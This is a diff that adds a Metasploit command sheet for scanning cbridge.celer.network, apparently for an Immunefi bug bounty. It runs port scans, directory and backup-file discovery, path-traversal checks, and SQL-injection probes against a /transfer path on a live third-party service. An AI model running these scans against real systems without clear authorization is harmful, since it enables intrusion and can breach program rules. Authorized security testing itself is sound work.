@@ -1,0 +1,142 @@
+==========================================
+METASPLOIT COMMANDS FOR CBRIDGE INVESTIGATION
+==========================================
+
+Target: cbridge.celer.network
+Purpose: Vulnerability discovery for Immunefi bug bounty
+
+QUICK START:
+------------
+resource /Users/acc/cbridge_metasploit_simple.rc
+
+OR run commands manually:
+
+workspace -a cbridge_investigation
+workspace cbridge_investigation
+setg RHOSTS cbridge.celer.network
+
+use auxiliary/scanner/portscan/tcp
+set RHOSTS cbridge.celer.network
+set PORTS 80,443,8080,8443,3000,8000,8888,9000
+set THREADS 10
+run
+back
+
+use auxiliary/scanner/http/http_version
+set RHOSTS cbridge.celer.network
+set RPORT 80
+run
+back
+
+use auxiliary/scanner/http/http_version
+set RHOSTS cbridge.celer.network
+set RPORT 443
+run
+back
+
+use auxiliary/scanner/http/http_header
+set RHOSTS cbridge.celer.network
+set RPORT 80
+run
+back
+
+use auxiliary/scanner/http/http_header
+set RHOSTS cbridge.celer.network
+set RPORT 443
+run
+back
+
+use auxiliary/scanner/ssl/ssl_version
+set RHOSTS cbridge.celer.network
+set RPORT 443
+run
+back
+
+use auxiliary/scanner/http/options
+set RHOSTS cbridge.celer.network
+set RPORT 80
+run
+back
+
+use auxiliary/scanner/http/options
+set RHOSTS cbridge.celer.network
+set RPORT 443
+run
+back
+
+use auxiliary/scanner/http/title
+set RHOSTS cbridge.celer.network
+set RPORT 80
+run
+back
+
+use auxiliary/scanner/http/robots_txt
+set RHOSTS cbridge.celer.network
+set RPORT 80
+run
+back
+
+use auxiliary/scanner/http/dir_scanner
+set RHOSTS cbridge.celer.network
+set RPORT 80
+set THREADS 5
+run
+back
+
+use auxiliary/scanner/http/http_traversal
+set RHOSTS cbridge.celer.network
+set RPORT 80
+run
+back
+
+use auxiliary/scanner/http/backup_file
+set RHOSTS cbridge.celer.network
+set RPORT 80
+run
+back
+
+use auxiliary/scanner/http/blind_sql_query
+set RHOSTS cbridge.celer.network
+set RPORT 80
+set PATH /transfer
+run
+back
+
+use auxiliary/scanner/http/error_sql_injection
+set RHOSTS cbridge.celer.network
+set RPORT 80
+set PATH /transfer
+run
+back
+
+use auxiliary/scanner/http/trace
+set RHOSTS cbridge.celer.network
+set RPORT 80
+run
+back
+
+use auxiliary/scanner/http/dir_listing
+set RHOSTS cbridge.celer.network
+set RPORT 80
+run
+back
+
+use auxiliary/scanner/http/replace_ext
+set RHOSTS cbridge.celer.network
+set RPORT 80
+run
+back
+
+hosts
+services
+loot
+
+==========================================
+NOTES:
+- Some modules may require explicit RHOSTS setting
+- Results will be saved to Metasploit database
+- Check loot directory for saved certificates/data
+- Review hosts and services for discovered information
+==========================================
+
+
